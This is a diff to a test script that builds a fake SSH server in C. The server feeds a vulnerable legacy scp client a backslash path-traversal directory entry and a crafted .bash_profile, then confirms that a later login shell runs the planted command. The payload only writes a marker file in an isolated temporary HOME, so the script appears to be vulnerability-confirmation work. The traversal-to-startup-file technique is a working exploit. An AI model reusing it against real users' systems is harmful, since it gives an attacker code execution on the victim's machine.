@@ -4,9 +4,11 @@ repo=$(pwd -P)
 tmp=$(mktemp -d)
 trap 'rm -rf "$tmp"' EXIT HUP INT TERM
 mkdir -p "$tmp/home/a/b/target"
+expected_home=$(cygpath -u "$tmp/home")
 
 cat > "$tmp/fake-ssh.c" <<'EOF'
-#include <stddef.h>
+#include <stdio.h>
+#include <string.h>
 #include <unistd.h>
 
 static int read_ack(void) {
@@ -19,52 +21,80 @@ static int send_data(const char *s, size_t len) {
 int main(void) {
 	static const char source_dir[] = "D0755 0 source\n";
 	static const char traversal_dir[] = "D0755 0 ..\\..\\..\\..\n";
-	static const char profile[] = "C0644 43 .bash_profile\n";
-	static const char payload[] = "printf 'RCE_MARKER\\n' > \"$HOME/RCE_MARKER\"\n";
+	static const char payload[] =
+	    "printf 'RCE_MARKER|%s\\n' \"$HOME\" > \"$HOME/RCE_MARKER\"\n";
+	char profile_header[128];
+	int n;
+
 	if (read_ack() != 0) return 10;
 	if (send_data(source_dir, sizeof(source_dir)-1) != 0) return 11;
 	if (read_ack() != 0) return 12;
 	if (send_data(traversal_dir, sizeof(traversal_dir)-1) != 0) return 13;
 	if (read_ack() != 0) return 14;
-	if (send_data(profile, sizeof(profile)-1) != 0) return 15;
-	if (read_ack() != 0) return 16;
-	if (send_data(payload, sizeof(payload)-1) != 0) return 17;
-	if (send_data("\0", 1) != 0) return 18;
-	if (read_ack() != 0) return 19;
-	if (send_data("E\n", 2) != 0) return 20;
-	if (read_ack() != 0) return 21;
-	if (send_data("E\n", 2) != 0) return 22;
-	if (read_ack() != 0) return 23;
+	n = snprintf(profile_header, sizeof(profile_header),
+	    "C0644 %zu .bash_profile\n", strlen(payload));
+	if (n < 0 || (size_t)n >= sizeof(profile_header)) return 15;
+	if (send_data(profile_header, (size_t)n) != 0) return 16;
+	if (read_ack() != 0) return 17;
+	if (send_data(payload, strlen(payload)) != 0) return 18;
+	if (send_data("\0", 1) != 0) return 19;
+	if (read_ack() != 0) return 20;
+	if (send_data("E\n", 2) != 0) return 21;
+	if (read_ack() != 0) return 22;
+	if (send_data("E\n", 2) != 0) return 23;
+	if (read_ack() != 0) return 24;
 	return 0;
 }
 EOF
 gcc -Wall -Wextra -O2 -o "$tmp/fake-ssh.exe" "$tmp/fake-ssh.c"
 
-(
+if ! (
 	cd "$tmp"
-	HOME="$tmp/home" "$repo/scp.exe" -O -r -S "$tmp/fake-ssh.exe" fakehost:source home/a/b/target
-)
+	HOME="$expected_home" "$repo/scp.exe" -O -r -S "$tmp/fake-ssh.exe" fakehost:source home/a/b/target
+) >"$tmp/scp.out" 2>&1; then
+	echo "FAIL: vulnerable baseline did not complete the malicious legacy SCP transfer."
+	cat "$tmp/scp.out"
+	exit 1
+fi
 
 if [ ! -f "$tmp/home/.bash_profile" ]; then
-	echo "FAIL: traversal did not place the harmless startup file in the isolated HOME."
-	find "$tmp" -maxdepth 6 -type f -print
+	echo "FAIL: traversal did not place .bash_profile in the isolated HOME."
+	cat "$tmp/scp.out"
+	find "$tmp" -maxdepth 7 -type f -print
 	exit 1
 fi
 if [ -e "$tmp/home/RCE_MARKER" ]; then
-	echo "FAIL: marker existed before shell startup; test is invalid."
+	echo "FAIL: marker existed before the login shell started."
 	exit 1
 fi
 
-# Execute only a harmless marker-writing command in this disposable HOME.
-HOME="$tmp/home" bash --login -c 'exit 0'
-
+# Capture the login shell's effective HOME and trace the startup-file loading.
+login_home=$(HOME="$expected_home" bash --login -x -c 'printf "%s" "$HOME"' 2>"$tmp/bash-startup.trace")
+if [ "$login_home" != "$expected_home" ]; then
+	echo "FAIL: login shell did not retain the isolated HOME."
+	printf 'expected HOME: %s\nactual HOME:   %s\n' "$expected_home" "$login_home"
+	cat "$tmp/bash-startup.trace"
+	exit 1
+fi
 if [ ! -f "$tmp/home/RCE_MARKER" ]; then
-	echo "NO RCE: the startup file was written, but login-shell startup did not execute its marker payload."
+	echo "FAIL: isolated login shell did not execute the received .bash_profile."
 	cat "$tmp/home/.bash_profile"
+	cat "$tmp/bash-startup.trace"
 	exit 1
 fi
-if [ "$(cat "$tmp/home/RCE_MARKER")" != "RCE_MARKER" ]; then
-	echo "FAIL: marker content mismatch."
+expected_marker="RCE_MARKER|$expected_home"
+actual_marker=$(cat "$tmp/home/RCE_MARKER")
+if [ "$actual_marker" != "$expected_marker" ]; then
+	echo "FAIL: marker does not prove execution with the isolated HOME."
+	printf 'expected: %s\nactual:   %s\n' "$expected_marker" "$actual_marker"
 	exit 1
 fi
-echo "CONFIRMED RCE CONDITION: malicious legacy SCP wrote .bash_profile outside the destination, and a subsequent login shell executed its harmless marker command."
+if ! grep -Fq "$tmp/home/.bash_profile" "$tmp/bash-startup.trace"; then
+	echo "FAIL: bash trace does not show the isolated .bash_profile being sourced."
+	cat "$tmp/bash-startup.trace"
+	exit 1
+fi
+
+echo "CONFIRMED: vulnerable legacy SCP wrote .bash_profile outside the requested destination."
+echo "CONFIRMED: subsequent login shell retained the isolated HOME and sourced that exact file."
+echo "CONFIRMED CONDITIONAL CODE EXECUTION: isolated marker content: $actual_marker"
